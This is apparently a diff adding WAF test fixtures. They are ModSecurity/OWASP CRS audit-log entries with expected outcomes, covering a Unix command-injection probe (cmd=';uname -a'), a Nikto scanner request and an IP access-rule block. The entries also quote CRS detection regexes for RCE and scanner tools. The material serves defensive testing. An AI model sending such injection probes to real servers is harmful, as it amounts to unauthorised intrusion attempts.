+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Pattern match \"(?i)(?:b[\\\\\\\\\"'\\\\\\\\\\\\\\\\)\\\\\\\\\\\\\\\\[\\\\\\\\\\\\\\\\x5c]*(?:(?:(?:\\\\\\\\\\\\\\\\|\\\\\\\\\\\\\\\\||&&)[\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b]*)?\\\\\\\\\\\\\\\\$[!#\\\\\\\\\\\\\\\\(\\\\\\\\\\\\\\\\*\\\\\\\\\\\\\\\\-0-9\\\\\\\\\\\\\\\\?@_a-\\\\\\\\\\\\\\\\{]*)?\\\\\\\\\\\\\\\\x5c?u[\\\\\\\\\"'\\\\\\\\\\\\\\\\)\\\\\\\\\\\\\\\\[\\\\\\\\\\\\\\\\x5c]*(?:(?:(?:\\\\\\\\\\\\\\\\|\\\\\\\\\\\\\\\\||&&)[\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b]*)?\\\\\\\\\\\\\\\\$[!#\\\\\\\\\\\\\\\\(\\\\\\\\\\\\\\\\*\\\\\\\\\\\\\\\\-0-9\\\\\\\\\\\\\\\\?@_a-\\\\\\\\\\\\\\\\{]*)?\\\\\\\\\\\\\\\\x5c?s[\\\\\\\\\"'\\\\\\\\\\\\\\\\)\\\\\\\\\\\\\\\\[\\\\\\\\\\\\\\\\x5c]*(?:(?:(?:\\\\\\\\\\\\\\\\|\\\\\\\\\\\\\\\\||&&)[\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b]*)?\\\\\\\\\\\\\\\\$[!#\\\\\\\\\\\\\\\\(\\\\\\\\\\\\\\\\*\\\\\\\\\\\\\\\\-0-9\\\\\\\\ ...\" at ARGS:cmd. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-932-APPLICATION-ATTACK-RCE.conf\"] [line \"187\"] [id \"932235\"] [msg \"Remote Command Execution: Unix Command Injection (command without evasion)\"] [data \"Matched Data: ;uname  found within ARGS:cmd: ;uname -a\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-shell\"] [tag \"platform-unix\"] [tag \"attack-rce\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-RCE\"] [tag \"capec/1000/152/248/88\"] [hostname \"monitor.localhost\"] [uri \"/fx-rce-monitor/\"] [unique_id \"axnjcROMhWkGeApQhMoEBgAAAEQ\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Pattern match \"(?i)(?:^(?:json\\\\\\\\\\\\\\\\.|\\\\\\\\\\\\\\\\x5c)?|b[\\\\\\\\\"'\\\\\\\\\\\\\\\\)\\\\\\\\\\\\\\\\[\\\\\\\\\\\\\\\\x5c]*(?:(?:(?:\\\\\\\\\\\\\\\\|\\\\\\\\\\\\\\\\||&&)[\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b]*)?\\\\\\\\\\\\\\\\$[!#\\\\\\\\\\\\\\\\(\\\\\\\\\\\\\\\\*\\\\\\\\\\\\\\\\-0-9\\\\\\\\\\\\\\\\?@_a-\\\\\\\\\\\\\\\\{]*)?\\\\\\\\\\\\\\\\x5c?u[\\\\\\\\\"'\\\\\\\\\\\\\\\\)\\\\\\\\\\\\\\\\[\\\\\\\\\\\\\\\\x5c]*(?:(?:(?:\\\\\\\\\\\\\\\\|\\\\\\\\\\\\\\\\||&&)[\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b]*)?\\\\\\\\\\\\\\\\$[!#\\\\\\\\\\\\\\\\(\\\\\\\\\\\\\\\\*\\\\\\\\\\\\\\\\-0-9\\\\\\\\\\\\\\\\?@_a-\\\\\\\\\\\\\\\\{]*)?\\\\\\\\\\\\\\\\x5c?s[\\\\\\\\\"'\\\\\\\\\\\\\\\\)\\\\\\\\\\\\\\\\[\\\\\\\\\\\\\\\\x5c]*(?:(?:(?:\\\\\\\\\\\\\\\\|\\\\\\\\\\\\\\\\||&&)[\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b]*) ...\" at ARGS:cmd. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-932-APPLICATION-ATTACK-RCE.conf\"] [line \"517\"] [id \"932260\"] [msg \"Remote Command Execution: Direct Unix Command Execution\"] [data \"Matched Data: ;uname  found within ARGS:cmd: ;uname -a\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-shell\"] [tag \"platform-unix\"] [tag \"attack-rce\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-RCE\"] [tag \"capec/1000/152/248/88\"] [hostname \"monitor.localhost\"] [uri \"/fx-rce-monitor/\"] [unique_id \"axnjcROMhWkGeApQhMoEBgAAAEQ\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Unconditional match in SecAction. [file \"/etc/modsecurity.d/owasp-crs/rules/RESPONSE-980-CORRELATION.conf\"] [line \"99\"] [id \"980170\"] [msg \"Anomaly Scores: (Inbound Scores: blocking=10, detection=10, per_pl=10-0-0-0, threshold=1000000) - (Outbound Scores: blocking=0, detection=0, per_pl=0-0-0-0, threshold=1000000) - (SQLI=0, XSS=0, RFI=0, LFI=0, RCE=10, PHPI=0, HTTP=0, SESS=0, COMBINED_SCORE=10)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"reporting\"] [tag \"OWASP_CRS\"] [hostname \"monitor.localhost\"] [uri \"/fx-rce-monitor/\"] [unique_id \"axnjcROMhWkGeApQhMoEBgAAAEQ\"]"
+    ],
+    "handler": "proxy-server",
+    "messages": [
+     "Warning. Pattern match \"(?i)(?:b[\\\"'\\\\)\\\\[\\\\x5c]*(?:(?:(?:\\\\|\\\\||&&)[\\\\s\\\\x0b]*)?\\\\$[!#\\\\(\\\\*\\\\-0-9\\\\?@_a-\\\\{]*)?\\\\x5c?u[\\\"'\\\\)\\\\[\\\\x5c]*(?:(?:(?:\\\\|\\\\||&&)[\\\\s\\\\x0b]*)?\\\\$[!#\\\\(\\\\*\\\\-0-9\\\\?@_a-\\\\{]*)?\\\\x5c?s[\\\"'\\\\)\\\\[\\\\x5c]*(?:(?:(?:\\\\|\\\\||&&)[\\\\s\\\\x0b]*)?\\\\$[!#\\\\(\\\\*\\\\-0-9\\ ...\" at ARGS:cmd. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-932-APPLICATION-ATTACK-RCE.conf\"] [line \"187\"] [id \"932235\"] [msg \"Remote Command Execution: Unix Command Injection (command without evasion)\"] [data \"Matched Data: ;uname  found within ARGS:cmd: ;uname -a\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-shell\"] [tag \"platform-unix\"] [tag \"attack-rce\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-RCE\"] [tag \"capec/1000/152/248/88\"]",
+     "Warning. Pattern match \"(?i)(?:^(?:json\\\\.|\\\\x5c)?|b[\\\"'\\\\)\\\\[\\\\x5c]*(?:(?:(?:\\\\|\\\\||&&)[\\\\s\\\\x0b]*)?\\\\$[!#\\\\(\\\\*\\\\-0-9\\\\?@_a-\\\\{]*)?\\\\x5c?u[\\\"'\\\\)\\\\[\\\\x5c]*(?:(?:(?:\\\\|\\\\||&&)[\\\\s\\\\x0b]*)?\\\\$[!#\\\\(\\\\*\\\\-0-9\\\\?@_a-\\\\{]*)?\\\\x5c?s[\\\"'\\\\)\\\\[\\\\x5c]*(?:(?:(?:\\\\|\\\\||&&)[\\\\s\\\\x0b]*) ...\" at ARGS:cmd. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-932-APPLICATION-ATTACK-RCE.conf\"] [line \"517\"] [id \"932260\"] [msg \"Remote Command Execution: Direct Unix Command Execution\"] [data \"Matched Data: ;uname  found within ARGS:cmd: ;uname -a\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-shell\"] [tag \"platform-unix\"] [tag \"attack-rce\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-RCE\"] [tag \"capec/1000/152/248/88\"]",
+     "Warning. Unconditional match in SecAction. [file \"/etc/modsecurity.d/owasp-crs/rules/RESPONSE-980-CORRELATION.conf\"] [line \"99\"] [id \"980170\"] [msg \"Anomaly Scores: (Inbound Scores: blocking=10, detection=10, per_pl=10-0-0-0, threshold=1000000) - (Outbound Scores: blocking=0, detection=0, per_pl=0-0-0-0, threshold=1000000) - (SQLI=0, XSS=0, RFI=0, LFI=0, RCE=10, PHPI=0, HTTP=0, SESS=0, COMBINED_SCORE=10)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"reporting\"] [tag \"OWASP_CRS\"]"
+    ],
+    "producer": [
+     "ModSecurity for Apache/2.9.15 (http://www.modsecurity.org/)",
+     "OWASP_CRS/4.31.0"
+    ],
+    "response_body_dechunked": true,
+    "server": "Apache"
+   },
+   "request": {
+    "headers": {
+     "Accept": "*/*",
+     "Host": "monitor.localhost",
+     "User-Agent": "curl/8.7.1",
+     "X-Forwarded-Host": "monitor.localhost",
+     "X-Forwarded-Port": "80",
+     "X-Forwarded-Proto": "http",
+     "X-Forwarded-Server": "161722e3516b"
+    },
+    "request_line": "GET /fx-rce-monitor/?cmd=%3Buname%20-a HTTP/1.1"
+   },
+   "response": {
+    "body": "",
+    "headers": {
+     "Content-Length": "0",
+     "Content-Type": "application/octet-stream",
+     "X-Frame-Options": "SAMEORIGIN"
+    },
+    "protocol": "HTTP/1.1",
+    "status": 200
+   },
+   "transaction": {
+    "local_address": "192.0.2.10",
+    "local_port": 8080,
+    "remote_address": "203.0.113.7",
+    "remote_port": 40054,
+    "time": "09/Dec/2026:23:25:37.641556 +0000",
+    "transaction_id": "axnjcROMhWkGeApQhMoEBgAAAEQ"
+   }
+  },
+  "expect_action": "monitored",
+  "expect_category": "Remote code execution"
+ },
+ {
+  "entry": {
+   "audit_data": {
+    "engine_mode": "ENABLED",
+    "error_messages": [
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Pattern match \"(?i)^(?:UserA|user-a)gent$|a(?:rachni|ppspider|cunetix)|Moz(?:illa/(?:6\\\\\\\\\\\\\\\\.0|5\\\\\\\\\\\\\\\\.(?:g|0 \\\\\\\\\\\\\\\\(compatible; (?:Panoptic|AppScan;))|4\\\\\\\\\\\\\\\\.0 \\\\\\\\\\\\\\\\(Hydra\\\\\\\\\\\\\\\\))|lila)|be(?:tabot|wica-security-scan)|BFAC|c(?:ommix|msmap)|D(?:etectify|otDotPwn)|d(?:irbuster|roopescan)|f( ...\" at REQUEST_HEADERS:User-Agent. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-913-SCANNER-DETECTION.conf\"] [line \"60\"] [id \"913100\"] [msg \"Found User-Agent associated with security scanner\"] [data \"Matched Data: Nikto found within REQUEST_HEADERS:User-Agent: Nikto/2.5.0\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-multi\"] [tag \"platform-multi\"] [tag \"attack-reputation-scanner\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/SCANNER-DETECTION\"] [tag \"capec/1000/118/224/541/310\"] [hostname \"monitor.localhost\"] [uri \"/fx-scanner-monitor/\"] [unique_id \"axnjcROMhWkGeApQhMoEBwAAAEY\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Unconditional match in SecAction. [file \"/etc/modsecurity.d/owasp-crs/rules/RESPONSE-980-CORRELATION.conf\"] [line \"99\"] [id \"980170\"] [msg \"Anomaly Scores: (Inbound Scores: blocking=5, detection=5, per_pl=5-0-0-0, threshold=1000000) - (Outbound Scores: blocking=0, detection=0, per_pl=0-0-0-0, threshold=1000000) - (SQLI=0, XSS=0, RFI=0, LFI=0, RCE=0, PHPI=0, HTTP=0, SESS=0, COMBINED_SCORE=5)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"reporting\"] [tag \"OWASP_CRS\"] [hostname \"monitor.localhost\"] [uri \"/fx-scanner-monitor/\"] [unique_id \"axnjcROMhWkGeApQhMoEBwAAAEY\"]"
+    ],
+    "handler": "proxy-server",
+    "messages": [
+     "Warning. Pattern match \"(?i)^(?:UserA|user-a)gent$|a(?:rachni|ppspider|cunetix)|Moz(?:illa/(?:6\\\\.0|5\\\\.(?:g|0 \\\\(compatible; (?:Panoptic|AppScan;))|4\\\\.0 \\\\(Hydra\\\\))|lila)|be(?:tabot|wica-security-scan)|BFAC|c(?:ommix|msmap)|D(?:etectify|otDotPwn)|d(?:irbuster|roopescan)|f( ...\" at REQUEST_HEADERS:User-Agent. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-913-SCANNER-DETECTION.conf\"] [line \"60\"] [id \"913100\"] [msg \"Found User-Agent associated with security scanner\"] [data \"Matched Data: Nikto found within REQUEST_HEADERS:User-Agent: Nikto/2.5.0\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-multi\"] [tag \"platform-multi\"] [tag \"attack-reputation-scanner\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/SCANNER-DETECTION\"] [tag \"capec/1000/118/224/541/310\"]",
+     "Warning. Unconditional match in SecAction. [file \"/etc/modsecurity.d/owasp-crs/rules/RESPONSE-980-CORRELATION.conf\"] [line \"99\"] [id \"980170\"] [msg \"Anomaly Scores: (Inbound Scores: blocking=5, detection=5, per_pl=5-0-0-0, threshold=1000000) - (Outbound Scores: blocking=0, detection=0, per_pl=0-0-0-0, threshold=1000000) - (SQLI=0, XSS=0, RFI=0, LFI=0, RCE=0, PHPI=0, HTTP=0, SESS=0, COMBINED_SCORE=5)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"reporting\"] [tag \"OWASP_CRS\"]"
+    ],
+    "producer": [
+     "ModSecurity for Apache/2.9.15 (http://www.modsecurity.org/)",
+     "OWASP_CRS/4.31.0"
+    ],
+    "response_body_dechunked": true,
+    "server": "Apache"
+   },
+   "request": {
+    "headers": {
+     "Accept": "*/*",
+     "Host": "monitor.localhost",
+     "User-Agent": "Nikto/2.5.0",
+     "X-Forwarded-Host": "monitor.localhost",
+     "X-Forwarded-Port": "80",
+     "X-Forwarded-Proto": "http",
+     "X-Forwarded-Server": "161722e3516b"
+    },
+    "request_line": "GET /fx-scanner-monitor/ HTTP/1.1"
+   },
+   "response": {
+    "body": "",
+    "headers": {
+     "Content-Length": "0",
+     "Content-Type": "application/octet-stream",
+     "X-Frame-Options": "SAMEORIGIN"
+    },
+    "protocol": "HTTP/1.1",
+    "status": 200
+   },
+   "transaction": {
+    "local_address": "192.0.2.10",
+    "local_port": 8080,
+    "remote_address": "203.0.113.7",
+    "remote_port": 40054,
+    "time": "09/Dec/2026:23:25:37.650396 +0000",
+    "transaction_id": "axnjcROMhWkGeApQhMoEBwAAAEY"
+   }
+  },
+  "expect_action": "monitored",
+  "expect_category": "Scanner"
+ },
+ {
+  "entry": {
+   "audit_data": {
+    "action": {
+     "intercepted": true,
+     "message": "Match of \"ipMatchFromFile /etc/modsecurity.d/owasp-crs/plugins/openwaf-lists/access-1.txt\" against \"REMOTE_ADDR\" required.",
+     "phase": 1
+    },
+    "engine_mode": "ENABLED",
+    "error_messages": [
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Access denied with code 403 (phase 1). Match of \"ipMatchFromFile /etc/modsecurity.d/owasp-crs/plugins/openwaf-lists/access-1.txt\" against \"REMOTE_ADDR\" required. [file \"/etc/modsecurity.d/owasp-crs/plugins/openwaf-before.conf\"] [line \"3\"] [id \"4106005\"] [msg \"Access rule [Admin office only]: IP not allowed\"] [data \"203.0.113.7\"] [severity \"CRITICAL\"] [tag \"openwaf\"] [tag \"openwaf/access\"] [hostname \"app.localhost\"] [uri \"/admin/\"] [unique_id \"axnjccHsB10mSy5YcXeLdAAAAIY\"]"
+    ],
+    "messages": [
+     "Access denied with code 403 (phase 1). Match of \"ipMatchFromFile /etc/modsecurity.d/owasp-crs/plugins/openwaf-lists/access-1.txt\" against \"REMOTE_ADDR\" required. [file \"/etc/modsecurity.d/owasp-crs/plugins/openwaf-before.conf\"] [line \"3\"] [id \"4106005\"] [msg \"Access rule [Admin office only]: IP not allowed\"] [data \"203.0.113.7\"] [severity \"CRITICAL\"] [tag \"openwaf\"] [tag \"openwaf/access\"]"
+    ],
+    "producer": [
+     "ModSecurity for Apache/2.9.15 (http://www.modsecurity.org/)",
+     "OWASP_CRS/4.31.0"
+    ],
+    "response_body_dechunked": true,
+    "server": "Apache"
+   },
+   "request": {
+    "headers": {
+     "Accept": "*/*",
+     "Host": "app.localhost",
+     "User-Agent": "curl/8.7.1",
+     "X-Forwarded-Host": "app.localhost",
+     "X-Forwarded-Port": "80",
+     "X-Forwarded-Proto": "http",
+     "X-Forwarded-Server": "161722e3516b"
+    },
+    "request_line": "GET /admin/?fx=access-block HTTP/1.1"
+   },
+   "response": {
+    "body": "",
+    "headers": {
+     "Content-Length": "239",
+     "Content-Type": "text/html; charset=iso-8859-1",
+     "X-Frame-Options": "SAMEORIGIN"
+    },
+    "protocol": "HTTP/1.1",
+    "status": 403
+   },
+   "transaction": {
+    "local_address": "192.0.2.10",
+    "local_port": 8080,
+    "remote_address": "203.0.113.7",
+    "remote_port": 40040,
+    "time": "09/Dec/2026:23:25:37.658017 +0000",
+    "transaction_id": "axnjccHsB10mSy5YcXeLdAAAAIY"
+   }
+  },
+  "expect_action": "blocked",
+  "expect_category": "Access rule"
+ }
+]
